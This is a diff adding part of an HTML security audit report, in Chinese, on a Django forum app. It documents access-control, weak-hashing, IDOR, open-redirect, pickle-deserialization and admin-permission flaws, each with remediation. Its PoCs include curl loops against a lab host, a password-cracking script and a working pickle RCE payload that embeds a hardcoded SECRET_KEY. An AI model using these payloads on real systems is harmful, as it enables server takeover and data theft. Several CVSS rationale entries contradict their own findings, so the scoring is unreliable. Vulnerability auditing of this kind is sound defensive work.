+          <div class="detail remediation"><strong>Remediation:</strong> 删除该调试视图（app/ylab 整个 app 从 INSTALLED_APPS/urls 移除）；若保留，使用 json.dumps() 对嵌入 JS 的字符串做 JSON 编码，并通过模板自动转义输出；对 attachment.name 做 base 名+字符白名单处理；添加 @login_required 与 @require_POST</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>受用户组限制的 Catalog 内容可被匿名读取（has_access 仅在写操作校验）</h3>
+          <p class="summary">Catalog 模型提供了 has_access(user)”（依据 catalog.groups 判断组权限），但写操作入口（add_post/replayAJAX/add_topic）才调用它；所有读入口（wiki.topic、wiki.catalog、wiki.ajax_show_catalog、wiki.ajax_topic、bbs.topic、bbs.catalog_forum、以及 RSS feed）完全没有检查，导致被限制了用户组的“私有”目录/主题及其帖子正文对任何匿名用户可见。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 URL 路径中的 topic/catalog id，攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/wiki/views.py:82-103（wiki.topic）与 52-79（wiki.catalog）直接 get(pk=id) 后渲染，未调用 topic.catalog.has_access(request.user)）</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/ydata/models.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/ydata/models.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>越权操作（app/wiki/views.py:82-103（wiki.topic）与 52-79（wiki.catalog）直接 get(pk=id) 后渲染，未调用 topic.catalog.has_access(request.user)）可修改不属于当前用户的数据</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 受组限制的私有版块内容（Topic 正文、帖子、标题）对匿名用户完全泄露（C:H），包括 /wiki/catalog/<id>/、/wiki/topic/<id>/、/bbs/catalog/<id>/、/bbs/topic/<id>/ 等多个入口</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：存在一个配置了 groups 的 Catalog（管理员在 /admin/catalog/<id>/edit/ 中指定），且其中至少一个 Topic。
+
+```bash
+# 匿名用户（无任何 Cookie）：
+curl -i http://192.168.229.128:8001/wiki/catalog/<RESTRICTED_CATALOG_ID>/
+curl -i http://192.168.229.128:8001/wiki/topic/<TOPIC_IN_CATALOG>/
+curl -i http://192.168.229.128:8001/bbs/topic/<TOPIC_IN_CATALOG>/
+```
+
+预期：均返回 200 并展示受限制版块的主题列表/正文（而不是 403）。对比：向同一主题回复时 `/wiki/topic/<id>/replayAJAX/` 会被 has_access 拦住并返回“您没有权限回复此帖！”，证明设计上确实要求限制读与写。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（全量对比写/读入口）+ 只读 http_probe 交叉核对] 代码确认：wiki/views.py:141（add_post）、wiki/views.py:423（replayAJAX）、wiki/views.py:172/192（ajax_add_topic/add_topic）均有 has_access 检查；而 topic()（line 81起）、catalog()（line 51起）、ajax_show_catalog()（line 346）、ajax_topic()（line 105）、bbs.catalog()/topic()/catalog_forum() 均无任何 has_access 调用。http_probe GET /wiki/topic/1/ → 302（库无该记录，无法在本实例完成受限制目录的端到端验证）；路由存在与重定向逻辑已确认。</div>
+          <div class="screenshot"><img src="probe/wiki_has_access_code.txt" alt="写/读入口 has_access 调用对比的代码证据（无浏览器截图工具）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/wiki_has_access_code.txt</p>'"><p>写/读入口 has_access 调用对比的代码证据（无浏览器截图工具）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在所有读取入口（wiki.topic / wiki.catalog / wiki.ajax_show_catalog / wiki.ajax_topic / bbs.catalog / bbs.topic / bbs.catalog_forum / LatestTopicFeed / 附件下载等）统一调用 catalog.has_access(request.user)，无权时返回 HttpResponseForbidden 或 404；建议写成 deduplicating helper 并在模板/视图层都检查，避免遗漏</div>
+        </div>
+        <div class="card" data-severity="high" data-category="crypto" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">crypto</span>
+          </div>
+          <h3>口令存储用单轮 SHA1 + 仅 20-bit 盐，且比较非恒定时间</h3>
+          <p class="summary">自写的认证模块用单轮 SHA1（兼容 md5）存密码，salt 仅取 5 个十六进制字符（get_hexdigest(...)[:5]，只有 20 bit 熵），且 check_password 用 == 直接比较摘要（非恒定时间）。单轮快速哈希 + 极小盐无法抵御 GPU/彩虹表爆破，与现代口令存储标准（PBKDF2/bcrypt/argon2）相差甚远。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Web 应用暴露在网络端口，攻击者可远程发送请求触发此漏洞</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/account/models.py:228-234（set_password：algo='sha1' + 5 位盐 + 单轮 SHA1）与 50-76（get_hexdigest/check_password 支持 md5/sha1 单轮哈希、非恒定时间比较））</td></tr><tr><td><b>PR</b></td><td>根据代码分析，该端点未设置认证保护（app/account/models.py），默认可匿名访问</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/account/models.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>密码学缺陷（app/account/models.py:228-234（set_password：algo='sha1' + 5 位盐 + 单轮 SHA1）与 50-76（get_hexdigest/check_password 支持 md5/sha1 单轮哈希、非恒定时间比较））使加密数据可被解密或签名可被伪造</td></tr><tr><td><b>I</b></td><td>该漏洞不直接导致数据被篡改</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 数据库/SQL 注入或备份泄露后可用 GPU/彩虹表快速批量破解用户口令（尤其弱口令）；盐空间小且可预测，不同用户可能出现碰撞前绵（5 位十六进制盐极易碰撞），进一步降低破解成本；非恒定时间比较存在微小测时侧道</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：获取数据库中的 password 字段（如通过 SQL 注入、备份、或 DEBUG 页面泄露）。
+
+```python
+# 密码格式： sha1$<5位十六进制盐>$<sha1(salt+password)>
+dump = 'sha1$3f9a2$' + hashlib.sha1(b'3f9a2' + b'password123').hexdigest()
+algo, salt, hsh = dump.split('$')
+assert hashlib.sha1(salt.encode() + b'password123').hexdigest() == hsh  # 确认算法
+
+# 离线爆破（无迭代、无 PBKDF 成本、无额外 pepper）
+import hashlib
+for pw in open('wordlist.txt'):
+    pw = pw.strip().encode()
+    if hashlib.sha1(salt.encode() + pw).hexdigest() == hsh:
+        print('CRACKED', pw); break
+```
+
+预期：单一 SHA1 可直接用 hashcat `mode 120` / 脚本高速爆破；另外盐仅有 16^5 = 1048576 种，用户间盐碰撞概率高。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（含算法参数推演）] 确认 app/account/models.py:228-234 set_password 硬编码 algo='sha1'，salt = get_hexdigest(algo, str(random.random()), str(random.random()))[:5]（5 个十六进制字符，20 bit 熵），存入格式为 'sha1$salt$sha1(salt+password)'；models.py:62-65 支持 md5/sha1 单轮；models.py:70-76 用 == 比较摘要，未使用恒定时间比较。未执行离线爆破（无需动态验证）。</div>
+          <div class="screenshot"><img src="probe/password_hash_alg.txt" alt="set_password / check_password 代码片段作为证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/password_hash_alg.txt</p>'"><p>set_password / check_password 代码片段作为证据</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 改用带成本的现代 KDF：Django 的 PBKDF2（django.contrib.auth.hashers.PBKDF2PasswordHasher）或 bcrypt/argon2，至少 10 万次迭代 + 每用户独立高熵盐；密码比较使用恒定时间函数（hmac.compare_digest）；删除 md5 兼容分支并在升级时强制重置旧密码；盐使用 secrets/os.urandom 而非 random.random()</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-015</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>附件下载/删除接口无鉴权与归属校验，可匿名遍历下载全站附件（IDOR）</h3>
+          <p class="summary">ydata.download_attachment 没有任何认证或权限校验（连 login_required 都没有），任何人只需遍历整数 id 即可下载全站所有附件；show_attachment() 同样无认证；remove_attachment() 只有 @login_required，没有 attachment.user == request.user 的所有权判断（任何登录用户都能打开任意附件的删除确认页）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 URL 路径中的附件 id（app/ydata/urls.py:9 r'^attachment/(?P<id>\d+)/download/$'），攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/ydata/views.py:117-149（download_attachment 无任何认证/授权直接读取并返回文件）与 109-114（remove_attachment 仅验登录，不验 ownership））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/ydata/views.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/ydata/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>越权删除操作（app/ydata/views.py:117-149（download_attachment 无任何认证/授权直接读取并返回文件）与 109-114（remove_attachment 仅验登录，不验 ownership））可销毁其他用户或全站的数据，且不可逆</td></tr><tr><td><b>A</b></td><td>批量删除操作（app/ydata/views.py:117-149（download_attachment 无任何认证/授权直接读取并返回文件）与 109-114（remove_attachment 仅验登录，不验 ownership））可导致大量数据丢失，服务功能部分不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 附件 ID 全局自增，匿名可遍历 /ydata/attachment/<id>/download/ 批量下载全部用户上传的附件（含受限目录中的文档），造成隐私/数据泄露；remove_attachment 任何登录用户都能看到任意附件的删除确认页</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：无（下载接口）或任意登录账号（remove 确认页）。附件 id 从 1 开始递增。
+
+```bash
+# 匿名遍历下载所有附件
+for i in $(seq 1 100); do
+  curl -s -o att_$i.bin -w '%{http_code} %{content_type} id='$i'\n' \
+    http://192.168.229.128:8001/ydata/attachment/$i/download/
+done
+
+# 任意登录用户查看他人附件的删除确认页（无所有权校验）
+curl -b c.txt -i http://192.168.229.128:8001/ydata/attachment/<OTHER_ID>/remove/
+```
+
+预期：200 且返回文件内容（Content-Disposition: attachment），无登录/CA TALOG 权限校验。
+
+注：本次探测时数据库无 Attachment 记录（/ydata/attachment/1/ 返回 404 “No Attachment matches the given query”），故未实际拉取文件。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉核对] 代码确认 download_attachment() 上无任何装饰器（ydata/views.py:117），直接 get_object_or_404(Attachment, pk=id) 后 open(a.get_absolute_path()) 读取并返回；remove_attachment() 仅有 @login_required。http_probe GET /ydata/attachment/1/ → 404 “No Attachment matches the given query”（路由存在、分支可进入，但本实例数据库无附件记录，故无法拉取真实文件验证）。</div>
+          <div class="screenshot"><img src="probe/ydata_attachment_idor.txt" alt="http_probe 对 /ydata/attachment/1/ 的 404 响应（路由与查询分支可达）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/ydata_attachment_idor.txt</p>'"><p>http_probe 对 /ydata/attachment/1/ 的 404 响应（路由与查询分支可达）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 为 download_attachment/show_attachment/remove_attachment 都加上 @login_required，并校验 request.user == a.user（或管理员）以及 a.topic.catalog.has_access(request.user)；将文件存储于不可直接通过 URL 访问的位置，下载拒绝响应时统一返回 404 避免存在性泄露</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="open_redirect" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-016</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (4.2)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">open_redirect</span>
+          </div>
+          <h3>admin 登录与删除视图使用未校验的 HTTP_REFERER 作为重定向目标（开放重定向）</h3>
+          <p class="summary">admin.login 将客户端可控的 HTTP_REFERER 存入 session['previous_url']，登录成功后直接用 HttpResponseRedirect 跳过去；admin 的 del_* 视图也直接 HttpResponseRedirect(request.META.get('HTTP_REFERER', '/'))。Referer 无任何域名/路径校验，可构造跨站跳转（开放重定向）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 4.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 HTTP Referer 请求头（request.META['HTTP_REFERER']），攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/admin/views.py:62 与 65（previous_url 取自 HTTP_REFERER 后直接 HttpResponseRedirect）；app/admin/views.py:354（del_catalog 类视图同理））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/admin/views.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>开放重定向需要受害者点击攻击者构造的恶意链接才会跳转到钓鱼站点</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/admin/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>开放重定向（app/admin/views.py:62 与 65（previous_url 取自 HTTP_REFERER 后直接 HttpResponseRedirect）；app/admin/views.py:354（del_catalog 类视图同理））可将用户引导至钓鱼站点，窃取登录凭证或 Session Cookie</td></tr><tr><td><b>I</b></td><td>开放重定向本身不修改服务端数据，仅控制客户端跳转目标</td></tr><tr><td><b>A</b></td><td>开放重定向不影响服务端可用性，仅影响客户端导航</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 登录管理员后被送往攻击者站点（钓鱼/二次骗信）；也可用于在日志/浏览器历史中伪装未授权重定向。属低风险补充项，但与 account.logout 的开放重定向根因独立（此处 sink 位于 admin 应用并使用 Referer 而非 next 参数）</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：受害者为管理员/staff，且从攻击者页面跳转到 /admin/login/。
+
+```html
+<!-- 攻击者页面诱导管理员点击：登录后会 302 回攻击者站 -->
+<a href="http://192.168.229.128:8001/admin/login/">管理员入口</a>
+<!-- 浏览器会携带 Referer: http://evil.example/ -->
+```
+
+管理员用 <ADMIN>/<PASSWORD> 登录后，服务器从 session['previous_url']（= Referer）取出 evil 地址并 302 重定向过去：
+
+```http
+POST /admin/login/ HTTP/1.1
+Referer: http://evil.example/
+```
+
+另：del_permission/del_group/del_user/del_catalog 也会 302 到 HTTP_REFERER，在登入状态下可直接由 Referer 头控制。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（结合已观察到的同类开放重定向行为）] 代码确认 app/admin/views.py:65 以 HTTP_REFERER 填充 previous_url、line 62 直接重定向；line 354 同样直接重定向到 Referer。参照同站已验证的开放重定向现象（http_probe GET /account/logout/?next=http://example.com/ → 302 Location: http://example.com/），该项目普遍缺少重定向目标校验。admin.login 的 POST 流程需凭据，属写操作，未执行。</div>
+          <div class="screenshot"><img src="probe/open_redirect_logout.txt" alt="同站已实测的开放重定向 302 响应（证明重定向目标未校验）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/open_redirect_logout.txt</p>'"><p>同站已实测的开放重定向 302 响应（证明重定向目标未校验）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 不要使用 HTTP_REFERER 作为重定向目标（浏览器可伪造/易受操控）；用白名单校验目标必须为本站相对路径（url_has_allowed_host_and_scheme），否则固定重定向到 /admin/</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="deserialization" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-017</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.8)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">deserialization</span>
+          </div>
+          <h3>session 数据使用 pickle 反序列化（md5(SECRET_KEY) 非 HMAC），SECRET_KEY 泄露即可 RCE/伪造管理员会话</h3>
+          <p class="summary">自写 session 中间件把 session 字典用 cPickle 序列化存入数据库（base64 + md5(pickled+SECRET_KEY) 校验），读取时直接 pickle.loads。反序列化前仅有的“防篡改”是 md5(pickled+SECRET_KEY)_hexdigest 拼在末尾（非 HMAC，易受长度扩展攻击）。配合本仓库已硬编码的 SECRET_KEY（settings.py:79，且 DEBUG 错误页会泄露），只要能在会话表中写入一条伪造记录（或找到一个合法的可写入面）即可触发 pickle 反序列化 RCE；至少也能伪造任意用户（含管理员）的 _auth_user_id 会话（完全认证绕过）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.8/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Web 应用暴露在网络端口，攻击者可远程发送请求触发此漏洞</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/sessions/backends/base.py:98（pickle.loads(解码后的 session_data)）与 app/sessions/models.py:67（Session.get_decoded 的 pickle.loads）；完整性保护仅用 md5(pickled+SECRET_KEY) 而非 HMAC）</td></tr><tr><td><b>PR</b></td><td>根据代码分析，该端点未设置认证保护（app/sessions/backends/base.py），默认可匿名访问</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/sessions/backends/base.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>反序列化/代码执行使攻击者可读取服务器上的任意文件，包括 app/sessions/backends/base.py 中的数据库配置、SECRET_KEY 和用户数据</td></tr><tr><td><b>I</b></td><td>攻击者可通过 pickle.__reduce__ 执行任意 Python 代码，完全控制服务器进程</td></tr><tr><td><b>A</b></td><td>RCE 可使攻击者终止服务进程、删除关键文件或耗尽系统资源</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 拿到 SECRET_KEY（本仓库已硬编码 + DEBUG 错误页会展示）后，向 ylinux_session.session_data 写入一个 pickle payload 即可在服务器上执行任意代码（典型 cPickle RCE），无需任何账号，直接接管服务器</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：已知 SECRET_KEY（仓库硬编码 'c#0cz^...$g@'，且 DEBUG 技术 500 页也会展示 settings）；以及能写入 ylinux_session 表（如 SQL 注入/数据库备份/或会话密钥碰撞）；若未拿到 DB 写权限则此路径不可用。
+
+```python
+import base64, cPickle, hashlib, os
+SECRET = 'c#0cz^i$lyr6*b*xe-t@0tqc_c3dnju=+c1lk^k7(r^7lhz$g@'
+
+class RCE(object):
+    def __reduce__(self):
+        return (os.system, ('id > /tmp/pwned',))
+
+pickled = cPickle.dumps({'x': RCE()})
+tamper = hashlib.md5(pickled + SECRET).hexdigest()
+blob = base64.b64encode(pickled + tamper).decode()
+print('INSERT INTO ylinux_session(session_key, session_data, expire_date) VALUES (\'%s\', \'%s\', \'2030-01-01\');' % ('a'*32, blob))
+```
+
+然后把 Cookie `sessionid=aaaaaaaa...`（32 个 a）发给任意请求即可触发 unpickle 执行命令；同一 payload 也可用于伪造 `_auth_user_id=1` 的管理员会话（完全认证绕过）。
+
+预期：服务器执行 os.system，/tmp/pwned 被创建；或伪造管理员会话成功登入。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证（SECRET_KEY 泄露面）] 代码确认 app/sessions/backends/base.py:87-102 与 app/sessions/models.py:60-71 均使用 cPickle/pickle.loads 且完整性校验为 md5_constructor(pickled + settings.SECRET_KEY) != tamper_check（非 HMAC）。同时 http_probe GET /me/999999/ 已返回 Django DEBUG 技术 500 页（含 settings 表），且 settings.py:79 直接硬编码 SECRET_KEY，已验证 SECRET_KEY 可得。未执行数据库写入/伪造会话（写操作被禁止）。</div>
+          <div class="screenshot"><img src="probe/debug_500_errorpage.txt" alt="已实测的 DEBUG 500 错误页（泄露 settings，含 SECRET_KEY），构成 pickle 伪造链的前置条件" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/debug_500_errorpage.txt</p>'"><p>已实测的 DEBUG 500 错误页（泄露 settings，含 SECRET_KEY），构成 pickle 伪造链的前置条件</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 改用标准的 session 序列化格式（django.contrib.sessions.serializers.JSONSerializer）；至少要使用带 MAC 的 HMAC-SHA256（而不是 md5(pickled+SECRET_KEY)，后者易受长度扩展攻击）；SECRET_KEY 必须从环境变量/密钥库注入并立即轮换；确保 session 的写入面仅限服务器，不依赖 SECRET_KEY 泄露也能保证 pickle 安全（根本修复是 JSON）</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-018</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>高危运维操作（杀进程 reboot、全站群发邮箱）仅由普通业务权限 ydata.delete_catalog 保护</h3>
+          <p class="summary">admin.reboot 视图（执行 os.system('killall -u <当前用户>') 杀掉整个 web 进程组的 fastcgi/cherrypy）仅由普通业务权限 ydata.delete_catalog 保护，注释也自认“先随便选个高级点的权限”。同一权限还保护 email_to_all（全站群发邮件）、push_news（全库用户 BCC 群发）、update_bbs（全表扫描写库），高影响运维动作重用业务权限，缺乏最小权限分离。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 URL /admin/reboot/ 的匿名/管理员 GET 请求（依赖权限），攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/admin/views.py:358-363（reboot 仅受 ydata.delete_catalog 保护，内部直接 os.system('killall -u %s')，目标用户名来自 os.popen('whoami')））</td></tr><tr><td><b>PR</b></td><td>需要普通用户凭证：需要已登录且拥有 ydata.delete_catalog 权限的账号（权限与风险不匹配），任何已注册用户均可利用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/admin/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>越权删除操作（app/admin/views.py:358-363（reboot 仅受 ydata.delete_catalog 保护，内部直接 os.system('killall -u %s')，目标用户名来自 os.popen('whoami')））可销毁其他用户或全站的数据，且不可逆</td></tr><tr><td><b>A</b></td><td>批量删除操作（app/admin/views.py:358-363（reboot 仅受 ydata.delete_catalog 保护，内部直接 os.system('killall -u %s')，目标用户名来自 os.popen('whoami')））可导致大量数据丢失，服务功能部分不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 拥有目录删除权的低权限用户即可让站点 web 进程被杀（拒绝服务）、向全站所有用户群发邮件（钓鱼/垃圾邮件）、触发全表扫描更新；权限模型与真实风险不匹配，也增加了 CSRF 下的危害面</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：一个拥有 `ydata.delete_catalog` 权限的（非 trust）账号 <USER>/<PASSWORD>。
+
+```bash
+# 1) 登录管理员后台
+curl -c c.txt -X POST http://192.168.229.128:8001/admin/login/ \
+  -d 'username=<USER>&password=<PASSWORD>'
+
+# 2) 用“删目录”权限就能触发进程自杀 / 全站群发邮件（GET 即可，无 CSRF 防护）
+curl -b c.txt -i http://192.168.229.128:8001/admin/reboot/
+curl -b c.txt -i http://192.168.229.128:8001/admin/push_news/
+curl -b c.txt -i http://192.168.229.128:8001/admin/update_bbs/
+```
+
+预期：reboot 执行 `killall -u <web_user>` 使全部服务进程被终止（http 连接断开）；push_news 向全库用户邮箱发信。
+
+本次探测对 /admin/reboot/ 的 http_probe 请求被工具状态变更保护规则拦下（未实际执行）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review；http_probe 尝试被保护规则拒绝] 代码确认 app/admin/views.py:358（reboot）、374（email_to_all）、410（update_bbs）、431（push_news）均使用 @permission_required('ydata.delete_catalog')（与删除目录相同的普通业务权限），reboot 内实现为 os.popen('whoami') + os.system('killall -u %s')。对 /admin/reboot/ 的 http_probe 被工具拒绝（路径命中状态变更保护规则），未实际执行。</div>
+          <div class="screenshot"><img src="probe/admin_highrisk_perms.txt" alt="admin 视图权限装饰器与 reboot 实现代码证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/admin_highrisk_perms.txt</p>'"><p>admin 视图权限装饰器与 reboot 实现代码证据</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 为 reboot/email_to_all/push_news/update_bbs 这些运维操作单独定义 superuser 级权限（如 is_superuser 或专用 perm），并要求 POST + 二次确认；最好移出 web 应用，改为管理命令行/运维脚本；不要在请求线程里执行 os.system('killall ...')</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
